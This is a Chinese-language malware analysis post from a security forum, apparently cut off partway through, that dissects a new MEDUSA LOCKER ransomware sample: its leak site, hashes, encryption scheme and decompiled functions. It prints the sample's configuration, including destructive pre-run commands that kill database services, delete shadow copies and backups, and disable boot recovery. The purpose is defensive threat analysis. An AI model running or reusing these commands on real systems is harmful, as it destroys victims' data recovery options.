@@ -1,0 +1,419 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>投稿文章：【病毒分析】新版勒索病毒MEDUSA LOCKER 首发深度分析</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>投稿文章：【病毒分析】新版勒索病毒MEDUSA LOCKER 首发深度分析</h1>
+
+<div class="meta">
+
+作者：sierting
+
+<br>
+
+发布时间：2025-11-22 14:44:55
+
+<br>
+
+浏览：2039
+
+&nbsp;&nbsp;
+
+评论：4
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">投稿文章：【病毒分析】新版勒索病毒MEDUSA LOCKER 首发深度分析</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2025-11-22 14:44:55</span>
+<span class="meta_comments"><a href="articles-74467.html#comments">4</a></span>
+                        <span class="meta_author"><a href="members-profile-15204.html" title="sierting" rel="author" class="article-meta-data"><i class="fa fa-user"></i>sierting</a></span>
+                        <span class="meta_eyes">2039</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><h2>1.背景</h2>
+<h3>1.1 家族介绍</h3>
+<p>MEDUSA LOCKER 家族于 2019 年 9 月出现，MEDUSA LOCKER 家族通常通过有漏洞的远程桌面协议（RDP）配置获取受害者设备访问权限，攻击者还经常使用电子邮件钓鱼和垃圾邮件活动——直接将勒索软件附加到电子邮件中——作为初始入侵渠道。
+MEDUSA LOCKER 对受害者的数据进行加密，并在包含加密文件的每个文件夹中留下带有勒索信。勒索信指示受害者向特定的比特币钱包地址提供勒索软件付款。MEDUSA LOCKER 似乎根据观察到的赎金支付拆分作为勒索软件即服务 （RaaS） 模型运行。典型的 RaaS 模型涉及勒索软件开发人员和在受害者系统上部署勒索软件的各种附属公司。MEDUSA LOCKER 家族付款似乎始终在附属公司之间分配，附属公司收到 55% 到 60% 的赎金;以及接收剩余部分的开发人员。</p>
+<h3>1.2 平台介绍</h3>
+<p>MEDUSA LOCKER家族提供两个暗网地址：一个是博客，另一个是聊天室。博客中留有Tox联系方式，并会公开受害者的信息，点击特定受害者后，可以查看其详细的泄露数据和赎金要求；聊天室则要求输入ID和联系邮箱，且支持上传一个被加密的文件进行测试。提交后，系统将为受害者生成一个聊天室，供其与MEDUSA LOCKER家族进行私密交流，其他人无法查看该对话内容。</p>
+<h4>1.2.1 博客页</h4>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/25111814530c44223be752eeef.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/25111814530c44223be752eeef.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>博客首页</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181453bcc6393e17fb5165.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181453bcc6393e17fb5165.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>数据详情页</p>
+<h4>1.2.2 聊天室页</h4>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/25111814545537c558b97e40ec.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/25111814545537c558b97e40ec.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>加载进入聊天室</p>
+<p>成功创建聊天室</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181514305ba234ed7f0d20.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181514305ba234ed7f0d20.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>聊天室页面</p>
+<h2>2.恶意文件基础信息</h2>
+<h3>2.1 恶意文件基本信息</h3>
+<p>文件名  bh538.exe
+编译器  Microsoft Visual C/C++(19.36.34810)[LTCG/C++]
+大小  1.72 MB
+操作系统  Windows(Vista)[AMD64, 64位, Console]
+模式  64 位
+类型  PE64
+字节序  LE
+MD5  7d64ffeb603fbe96a4b47982e2a1dd3f
+SHA1  f983c9e9216ad026edad6accb8962d90f8230019
+SHA256  ca4dfe28e1f18a1b8e0bcd825abe129ab46031ba4faed8777bc95da67371d83d</p>
+<h3>2.2 勒索信</h3>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181516652c112c36089c0a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181516652c112c36089c0a.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h2>3.加密后文件分析</h2>
+<h3>3.1威胁分析</h3>
+<p>病毒家族  MEDUSA LOCKER
+首次出现时间/捕获分析时间  2025/09/9 || 2025/09/11
+威胁类型  勒索软件，加密病毒
+加密文件扩展名  .blackheart588
+勒索信文件名  read_to_decrypt_files.html
+有无免费解密器？  无
+联系邮箱 [email]<a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="f095939f86958289c1b083919c919d918499de869980">[email&nbsp;protected]</a>[/email]  [email]<a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="d3a1b6b0bca5b6a1aae293b2bebdbaaab2a7fdabaaa9">[email&nbsp;protected]</a>[/email]
+感染症状
+无法打开存储在计算机上的文件，以前功能的文件现在具有不同的扩展名（例如，solar.docx.blackheart588）。桌面上会显示一条勒索要求消息。网络犯罪分子要求支付赎金（通常以比特币）来解锁您的文件。
+感染方式
+受感染的电子邮件附件（宏）、恶意广告、漏洞利用、恶意链接
+受灾影响
+文件都经过加密，如果不支付赎金就无法打开。其他密码窃取木马和恶意软件感染可以与勒索软件感染一起安装。</p>
+<h3>3.2 加密的测试文件</h3>
+<p>文件名  sierting.txt</p>
+<p>具体内容：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/25111815177ccbf70079c82b36.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/25111815177ccbf70079c82b36.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181518d2e961171df54f8c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181518d2e961171df54f8c.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>加密文件名特征：
+加密文件名 = 原始文件名+blackheart588 ，例如：sierting.txt.blackheart588
+加密文件数据特征：
+对于文件的加密根据如下配置，条状加密，其中每一条都为1136023字节，当加密字节累计超过3853566字节后就不再加密。
+"bytesCryptAndSkip": 1136023, 
+"bytesForEncrypt": 3853566,</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181518807f0d3ec94998ed.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181518807f0d3ec94998ed.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>加密算法：
+chacha密钥生成：
+KEY：
+使用如下函数生成随机的key</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181519c1dfc914b70d57b1.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181519c1dfc914b70d57b1.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>RSA密钥生成：
+公私钥对：
+生成公私钥对</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181519e8b98768bdf91526.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181519e8b98768bdf91526.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>程序执行流程：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/251118152070a2f70e291fe5b1.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/251118152070a2f70e291fe5b1.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h2>4逆向分析</h2>
+<h3>4.1加密器逆向分析</h3>
+<h4>4.1.1main函数</h4>
+<p>创建多个线程</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181524713f65e86f5bcc33.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181524713f65e86f5bcc33.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181525ff32b773b3b07ede.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181525ff32b773b3b07ede.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181525eabd3dad7e6d146a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181525eabd3dad7e6d146a.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181525eff7af9475de0cec.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181525eff7af9475de0cec.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>执行如下命令</p>
+<pre><code>"rem Kill \"SQL\"",
+"taskkill -f -im sqlbrowser.exe",
+"taskkill -f -im sql writer.exe",
+"taskkill -f -im sqlserv.exe",
+"taskkill -f -im msmdsrv.exe",
+"taskkill -f -im MsDtsSrvr.exe",
+"taskkill -f -im sqlceip.exe",
+"taskkill -f -im fdlauncher.exe",
+"taskkill -f -im Ssms.exe",
+"taskkill -f -im SQLAGENT.EXE",
+"taskkill -f -im fdhost.exe",
+"taskkill -f -im ReportingServicesService.exe",
+"taskkill -f -im msftesql.exe",
+"taskkill -f -im pg_ctl.exe",
+"taskkill -f -impostgres.exe",
+"net stop MSSQLServerADHelper100",
+"net stop MSSQL$ISARS",
+"net stop MSSQL$MSFW",
+"net stop SQLAgent$ISARS",
+"net stop SQLAgent$MSFW",
+"net stop SQLBrowser",
+"net stop REportServer$ISARS",
+"net stop SQLWriter",
+"vssadmin.exe Delete Shadows /All /Quiet",
+"wbadmin delete backup -keepVersion:0 -quiet",
+"wbadmin DELETE SYSTEMSTATEBACKUP",
+"wbadmin DELETE SYSTEMSTABACKUP -deleteOldest",
+"wmic.exe SHADOWCOPY /nointeractive",
+"bcdedit.exe /set {default} recoverynabled No",
+"bcdedit.exe /set {default} bootstatuspolicy ignoreallfailures"</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181528bb36aa9211594dda.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181528bb36aa9211594dda.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181526031e900b5c2776fa.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181526031e900b5c2776fa.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/25111815272bf46460ea2ec0d9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/25111815272bf46460ea2ec0d9.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181527dcbcfa6dbb6a12d8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181527dcbcfa6dbb6a12d8.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181527859dd079b2ea12bb.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181527859dd079b2ea12bb.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>检测输入的参数，如果是-h提供帮助信息</p>
+<h4>4.1.2 ui_status_thread函数</h4>
+<p>显示加密进度窗口</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181529ad8f6b12d1a85901.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181529ad8f6b12d1a85901.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/251118152919229b89a3d248a7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/251118152919229b89a3d248a7.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181533a8e7ed35dccf1826.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181533a8e7ed35dccf1826.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/25111815347c4ec7db2734fbab.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/25111815347c4ec7db2734fbab.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>4.1.3 add_to_startup函数</h4>
+<p>权限维持函数，添加自启动</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/25111815351d6d25ea8affa134.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/25111815351d6d25ea8affa134.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/251118153662efd755309476a2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/251118153662efd755309476a2.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>4.1.4 clear_recycle_bin函数</h4>
+<p>清空回收站</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/251118153969852cca535f5799.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/251118153969852cca535f5799.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>4.1.5 set_background_image函数</h4>
+<p>更换壁纸，由于该勒索的配置中启用该功能，因为不会更换壁纸</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/25111815403be1b947f807a49b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/25111815403be1b947f807a49b.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>4.1.6 file_scan_thread函数</h4>
+<p>给扫描到的每个驱动器都分配线程执行目录扫描和加密任务</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181542bf514f7c3e2f2cca.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181542bf514f7c3e2f2cca.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>4.1.7 scan_directory_and_encrypt函数</h4>
+<p>判断路径是否位于排除目录中，排除的目录路径如下：</p>
+<pre><code>"C:\\perflogs",
+"C:\\Intel",
+"C:\\HP",
+"C:\\AMD",
+"C:\\Dell",
+"C:\\Drivers",
+"C:\\inetpub",
+"B:\\Boot",
+"A:\\Boot",
+"B:\\EFI",
+"A:\\EFI",
+"C:\\ProgramData\\Anydesk",
+":\\Boot"</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181545738f2889775c65c7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181545738f2889775c65c7.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/251118154568e7bc60db8c5ee1.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/251118154568e7bc60db8c5ee1.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181546c3aff120956be70b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181546c3aff120956be70b.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>如果扫描到的是目录就递归扫描</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/25111815465b4dbb384552c64e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/25111815465b4dbb384552c64e.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>判断后缀是否为黑名单，如果不是则进入加密，黑名单后缀如下：</p>
+<pre><code>".dll",
+".sys",
+".readtext*",
+".readtext95"</code></pre>
+<p>如果没有配置信息的话加密后缀为crypt，但是当前程序的配置信息如下，因此加密后缀为.blackheart588</p>
+<pre><code>{
+"backgroundImage": false,
+"backgroundImageData": "",
+"bytesCryptAndSkip": 1136023, 
+"bytesForEncrypt": 3853566,
+"chiperDrives": true,
+"encryptedFileExtension": ".blackheart588",
+"hideConsole": false,
+"masterPublicKey": "BgIAAACkAABSU0ExAAgAAAEAAQARdxsz/cuLEbEvHU8So1S/Gy+W8lMxU402zgeRJYdmOl27aMCNQuH6OdDOIe7uMU7IJcxoPPadwV3yZyL4Hzn+ywknxMurdAbWwX91z3OGGDwhvA3bO2NcU4Yc7uOCnRRjvGapShKe4JlF+OjFdOrOvc+80Yc6v27HBQdHwpRVW12AKm7x9uwdjBre9PgQ5UgqYIaPbtlqx5fKwja713PELH34IZ1gc8XIvZymkTVIgx8XVSTwPBkCuLtD61Qvmwy/NYxAcsNghdv+YuLMcW85RA/wRlY6h8PeExHfdLwt/ZVFV3hJ20lwMDF1l6DSHVCJIVyxQUozjD2uRl3agu6l\u0000",
+"openRequirementsOnFinish": false,
+"postRunCommands": [],
+"preRunCommands": [
+"rem Kill \"SQL\"",
+"taskkill -f -im sqlbrowser.exe",
+"taskkill -f -im sql writer.exe",
+"taskkill -f -im sqlserv.exe",
+"taskkill -f -im msmdsrv.exe",
+"taskkill -f -im MsDtsSrvr.exe",
+"taskkill -f -im sqlceip.exe",
+"taskkill -f -im fdlauncher.exe",
+"taskkill -f -im Ssms.exe",
+"taskkill -f -im SQLAGENT.EXE",
+"taskkill -f -im fdhost.exe",
+"taskkill -f -im ReportingServicesService.exe",
+"taskkill -f -im msftesql.exe",
+"taskkill -f -im pg_ctl.exe",
+"taskkill -f -impostgres.exe",
+"net stop MSSQLServerADHelper100",
+"net stop MSSQL$ISARS",
+"net stop MSSQL$MSFW",
+"net stop SQLAgent$ISARS",
+"net stop SQLAgent$MSFW",
+"net stop SQLBrowser",
+"net stop REportServer$ISARS",
+"net stop SQLWriter",
+"vssadmin.exe Delete Shadows /All /Quiet",
+"wbadmin delete backup -keepVersion:0 -quiet",
+"wbadmin DELETE SYSTEMSTATEBACKUP",
+"wbadmin DELETE SYSTEMSTABACKUP -deleteOldest",
+"wmic.exe SHADOWCOPY /nointeractive",
+"bcdedit.exe /set {default} recoverynabled No",
+"bcdedit.exe /set {default} bootstatuspolicy ignoreallfailures"
+],
+"regenerateKeysAlways": false,
+"removeRecycle": true,
+"requirementsFileDataUTF8": "&lt;!DOCTYPE html&gt;\n&lt;html lang=\"en\"&gt;\n&lt;head&gt;\n    &lt;meta charset=\"UTF-8\"&gt;\n    &lt;meta http-equiv=\"Content-Type\" content=\"text/html; charset=utf-8\"&gt;\n    &lt;meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\"&gt;\n    &lt;title&gt;Network Security Notification &amp;amp; Regulatory Report&lt;/title&gt;\n    &lt;link href=\"https://fonts.googleapis.com/css?family=Montserrat:100,200,300,regular,500,600,700,800,900,100italic,200italic,300italic,italic,500italic,600italic,700italic,800italic,900italic\" rel=\"stylesheet\"&gt;\n    &lt;link rel=\"stylesheet\" href=\"https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css\"&gt;\n    &lt;style&gt;\n        /* Base styles */\n        * {\n            margin: 0;\n            padding: 0;\n            box-sizing: border-box;\n            font-family: 'Montserrat', sans-serif;\n        }\n        \n        body {\n            background: linear-gradient(135deg, #0a0c14 0%, #191c25 100%);\n            color: #e0e0e0;\n            min-height: 100vh;\n            line-height: 1.6;\n            overflow-x: hidden;\n            position: relative;\n        }\n        \n        /* Background pattern */\n        .background {\n            position: fixed;\n            inset: 0;\n            background: \n                radial-gradient(circle at 10% 20%, rgba(220, 53, 70, 0.1) 0%, transparent 15%),\n                radial-gradient(circle at 90% 80%, rgba(220, 53, 70, 0.1) 0%, transparent 15%),\n                repeating-linear-gradient(45deg, rgba(25, 28, 37, 0.8) 0px, rgba(25, 28, 37, 0.8) 2px, transparent 2px, transparent 4px);\n            opacity: 0.6;\n            z-index: -1;\n        }\n        \n        /* Container for content */\n        .container {\n            max-width: 1200px;\n            margin: 0 auto;\n            padding: 20px;\n        }\n        \n        /* Notification header */\n        .notification-header {\n            text-align: center;\n            padding: 30px 0;\n            position: relative;\n            margin-bottom: 20px;\n        }\n        \n        .notification-header h1 {\n            font-size: 2.5rem;\n            margin-bottom: 15px;\n            background: linear-gradient(to right, #ff4d61, #dc3546);\n            -webkit-background-clip: text;\n            -webkit-text-fill-color: transparent;\n            text-shadow: 0 2px 10px rgba(220, 53, 70, 0.3);\n        }\n        \n        .identifier {\n            display: inline-block;\n            font-size: 1.2rem;\n            word-break: break-all;\n            background: rgba(220, 53, 70, 0.2);\n            padding: 15px 25px;\n            border-radius: 8px;\n            margin-top: 15px;\n            border: 1px solid #dc3546;\n            font-weight: 600;\n            letter-spacing: 1px;\n        }\n        \n        /* Main notification content */\n        .notification-content {\n            background: rgba(23, 23, 25, 0.9);\n            border-radius: 12px;\n            overflow: hidden;\n            box-shadow: 0 15px 40px rgba(0, 0, 0, 0.6);\n            margin-bottom: 50px;\n            backdrop-filter: blur(5px);\n            border: 1px solid rgba(255, 255, 255, 0.05);\n        }\n        \n        .notification-banner {\n            padding: 40px 20px;\n            text-align: center;\n            background: linear-gradient(90deg, #dc3546, #a71e2d);\n            position: relative;\n            overflow: hidden;\n        }\n        \n        .notification-banner::before {\n            content: \"\";\n            position: absolute;\n            top: 0;\n            left: 0;\n            right: 0;\n            height: 5px;\n            background: linear-gradient(90deg, transparent, #fff, transparent);\n        }\n        \n        .notification-banner h2 {\n            font-size: 2rem;\n            line-height: 1.4;\n            margin-bottom: 15px;\n            text-shadow: 0 2px 4px rgba(0, 0, 0, 0.4);\n        }\n        \n        .highlight {\n            background: rgba(0, 0, 0, 0.3);\n            padding: 8px 20px;\n            border-radius: 30px;\n            display: inline-block;\n            margin-top: 15px;\n            font-weight: 700;\n            font-size: 1.8rem;\n            letter-spacing: 1px;\n            border: 2px solid rgba(255, 255, 255, 0.2);\n        }\n        \n        .notification-body {\n            padding: 40px;\n            display: grid;\n            gap: 30px;\n        }\n        \n        .text-center {\n            text-align: center;\n        }\n        \n        .warning-box {\n            background: rgba(36, 37, 41, 0.8);\n            padding: 25px;\n            border-radius: 8px;\n            border-left: 5px solid #dc3546;\n            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.3);\n        }\n        \n        .warning-box b {\n            color: #ff4d61;\n            font-size: 1.1rem;\n        }\n        \n        p {\n            margin: 15px 0;\n            font-size: 1.05rem;\n            line-height: 1.7;\n        }\n        \n        a {\n            color: #ff4d61;\n            text-decoration: none;\n            transition: all 0.3s;\n            word-break: break-all;\n            font-weight: 500;\n        }\n        \n        a:hover {\n            color: white;\n            text-decoration: underline;\n        }\n        \n        .contact-container {\n            display: flex;\n            flex-wrap: wrap;\n            gap: 20px;\n            align-items: flex-start;\n            margin: 20px 0;\n        }\n        \n        .contact-container &gt; div {\n            flex: 1;\n            min-width: 250px;\n        }\n        \n        .urgent-alert {\n            color: #ff4d61;\n            font-weight: 700;\n            text-align: center;\n            padding: 20px;\n            background: rgba(220, 53, 70, 0.15);\n            border-radius: 8px;\n            margin: 30px 0;\n            border: 2px solid #dc3546;\n            animation: pulse 2s infinite;\n            font-size: 1.2rem;\n        }\n        \n        .contact-info {\n            margin: 25px 0;\n            padding: 15px;\n            background: rgba(36, 37, 41, 0.5);\n            border-radius: 8px;\n        }\n        \n        .tox-id {\n            font-family: monospace;\n            font-size: 0.95rem;\n            word-break: break-all;\n            background: rgba(255, 255, 255, 0.05);\n            padding: 12px;\n            border-radius: 6px;\n            margin-top: 8px;\n            border: 1px solid rgba(255, 255, 255, 0.1);\n        }\n        \n        @keyframes pulse {\n            0% { box-shadow: 0 0 0 0 rgba(220, 53, 70, 0.4); }\n            70% { box-shadow: 0 0 0 15px rgba(220, 53, 70, 0); }\n            100% { box-shadow: 0 0 0 0 rgba(220, 53, 70, 0); }\n        }\n        \n        /* Report section divider */\n        .report-divider {\n            text-align: center;\n            margin: 60px 0 40px;\n            position: relative;\n        }\n        \n        .report-divider h2 {\n            display: inline-block;\n            background: linear-gradient(90deg, #dc3546, #8b0000);\n            padding: 18px 50px;\n            border-radius: 50px;\n            font-size: 1.8rem;\n            position: relative;\n            z-index: 2;\n            box-shadow: 0 5px 20px rgba(220, 53, 70, 0.4);\n        }\n        \n        .report-divider::before {\n            content: \"\";\n            position: absolute;\n            top: 50%;\n            left: 0;\n            right: 0;\n            height: 3px;\n            background: linear-gradient(90deg, transparent, #dc3546, transparent);\n            z-index: 1;\n        }\n        \n        /* Report content styles */\n        .report-content {\n            background: rgba(23, 23, 25, 0.9);\n            color: #e0e0e0;\n            border-radius: 12px;\n            box-shadow: 0 15px 40px rgba(0, 0, 0, 0.6);\n            padding: 40px;\n            margin-bottom: 50px;\n            backdrop-filter: blur(5px);\n            border: 1px solid rgba(255, 255, 255, 0.05);\n        }\n        \n        .report-content h1 {\n            color: #ff4d61;\n            text-align: center;\n            border-bottom: 3px solid #dc3546;\n            padding-bottom: 15px;\n            margin-bottom: 40px;\n            font-size: 2.3rem;\n            text-shadow: 0 2px 4px rgba(0, 0, 0, 0.4);\n        }\n        \n        .report-content h2 {\n            color: #ff4d61;\n            border-left: 5px solid #3498db;\n            padding-left: 20px;\n            margin-top: 40px;\n            font-size: 1.7rem;\n        }\n        \n        .report-content h3 {\n            color: #ff4d61;\n            margin-top: 30px;\n            font-size: 1.4rem;\n        }\n        \n        .region-section {\n            margin-bottom: 40px;\n            padding: 25px;\n            background: rgba(36, 37, 41, 0.5);\n            border-radius: 10px;\n            border-left: 5px solid #3498db;\n            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.3);\n        }\n        \n        .eu-section {\n            border-left-color: #3498db;\n        }\n        \n        .usa-section {\n            border-left-color: #e74c3c;\n        }\n        \n        .asia-section {\n            border-left-color: #f39c12;\n        }\n        \n        .report-content table {\n            width: 100%;\n            border-collapse: collapse;\n            margin: 25px 0;\n            background: rgba(36, 37, 41, 0.7);\n            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.3);\n            border-radius: 8px;\n            overflow: hidden;\n        }\n        \n        .report-content th, .report-content td {\n            border: 1px solid rgba(68, 68, 68, 0.5);\n            padding: 15px;\n            text-align: left;\n        }\n        \n        .report-content th {\n            background-color: #dc3546;\n            color: white;\n            font-weight: bold;\n            font-size: 1.1rem;\n        }\n        \n        .report-content tr:nth-child(even) {\n            background-color: rgba(255, 255, 255, 0.03);\n        }\n        \n        .report-content tr:hover {\n            background-color: rgba(220, 53, 70, 0.1);\n        }\n        \n        .report-content .highlight {\n            background-color: rgba(255, 193, 7, 0.1);\n            padding: 20px;\n            border-left: 4px solid #ffc107;\n            margin: 25px 0;\n            border-radius: 8px;\n        }\n        \n        .report-content .fine-amount {\n            font-weight: bold;\n            color: #ff4d61;\n        }\n        \n        .report-content .case-study {\n            background: rgba(39, 174, 96, 0.1);\n            padding: 20px;\n            margin: 20px 0;\n            border-radius: 8px;\n            border-left: 4px solid #27ae60;\n        }\n        \n        .report-content .key-stats {\n            display: grid;\n            grid-template-columns: repeat(auto-fit, minmax(250px, 1fr));\n            gap: 25px;\n            margin: 40px 0;\n        }\n        \n        .report-content .stat-card {\n            background: linear-gradient(135deg, #dc3546 0%, #8b0000 100%);\n            color: white;\n            padding: 25px;\n            border-radius: 12px;\n            text-align: center;\n            box-shadow: 0 8px 20px rgba(0, 0, 0, 0.4);\n            transition: transform 0.3s;\n        }\n        \n        .report-content .stat-card:hover {\n            transform: translateY(-5px);\n        }\n        \n        .report-content .stat-number {\n            font-size: 2.5rem;\n            font-weight: bold;\n            display: block;\n            margin-bottom: 10px;\n            text-shadow: 0 2px 4px rgba(0, 0, 0, 0.4);\n        }\n        \n        .report-content .references {\n            background: rgba(255, 255, 255, 0.05);\n            padding: 25px;\n            margin-top: 50px;\n            border-radius: 10px;\n            font-size: 0.95rem;\n        }\n        \n        .report-content .references h3 {\n            color: #ff4d61;\n            margin-bottom: 20px;\n            text-align: center;\n        }\n        \n        .report-content .summary-section {\n            background: rgba(255, 193, 7, 0.1);\n            padding: 30px;\n            